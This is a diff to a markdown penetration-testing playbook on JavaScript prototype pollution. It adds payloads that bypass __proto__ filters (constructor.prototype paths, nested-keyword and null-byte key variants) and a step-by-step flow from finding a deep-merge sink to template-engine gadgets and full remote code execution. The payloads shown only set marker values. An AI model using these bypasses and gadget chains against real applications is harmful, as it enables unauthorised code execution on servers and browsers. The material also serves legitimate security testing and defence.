@@ -1,3 +1,10 @@
+---
+title: "JavaScript Prototype Pollution & Gadget Exploitation"
+domain: web
+tags: [prototype-pollution, javascript, nodejs, express, proto, gadget, rce, dom, 原型链污染, 前端安全]
+summary: "Identify client-side and server-side JavaScript prototype pollution, bypass __proto__ filters, and trace exploitable gadgets."
+---
+
 # Prototype Pollution — Expert Attack Playbook
 Routing note: prioritize PP when you see deep merges, recursive assign, `JSON.parse` followed by `Object.assign`, or URL queries converted to nested objects.
 
@@ -171,8 +178,63 @@ Prioritize use; automated tools can cause side effects on stateful applications.
 
 ---
 
-## Related routing
+## 4. BYPASS `__proto__` FILTERS
 
-- Input routing and multi-injection parallel entry -> [Injection Testing Router](./injection-checking.md).
-- Template execution chains (non-PP) -> [SSTI](./ssti.md).
-- Insecure deserialization (non-JS prototype) -> [Deserialization](./deserialization-insecure.md).
+### 4.1 constructor.prototype Path
+
+```json
+// Instead of:
+{"__proto__": {"polluted": "yes"}}
+
+// Use:
+{"constructor": {"prototype": {"polluted": "yes"}}}
+```
+
+### 4.2 Bracket Notation Variants
+
+```
+?constructor[prototype][polluted]=yes
+?__proto__[polluted]=yes
+?__pro__proto__to__[polluted]=yes   (if filter strips __proto__ once)
+```
+
+### 4.3 JSON Key Variations
+
+```json
+{"__proto__": {"a": 1}}
+{"constructor": {"prototype": {"a": 1}}}
+{"__proto__\u0000": {"a": 1}}
+```
+
+### 4.4 Key Distinction: Shallow vs Deep
+
+`Object.assign` does NOT pollute prototype (shallow copy, safe). Only recursive/deep merge functions are vulnerable. Always verify the merge depth.
+
+---
+
+## 5. EXPLOITATION FLOW
+
+```
+1. Find merge sink (../prototype-pollution/main document Section 0)
+   └── JSON body parsed and deep-merged into server object
+
+2. Confirm pollution:
+   └── {"__proto__":{"testxyz":"1"}} → check if testxyz appears globally
+
+3. Identify technology stack:
+   ├── Express + EJS → outputFunctionName gadget (Section 1.2)
+   ├── Express + Pug → block gadget (Section 1.3)
+   ├── Express + Handlebars → type/program gadget (Section 1.4)
+   ├── Any Node.js with child_process → shell/NODE_OPTIONS (Section 1.1)
+   ├── Client-side jQuery → DOM gadgets (Section 2.1)
+   ├── Client-side Lodash → template/sourceURL (Section 2.2)
+   └── Unknown → try KNOWN_GADGETS.md systematically
+
+4. Craft RCE/XSS payload matching gadget
+
+5. Verify with safe payload first (sleep / DNS callback)
+
+6. Escalate to full RCE
+```
+
+---
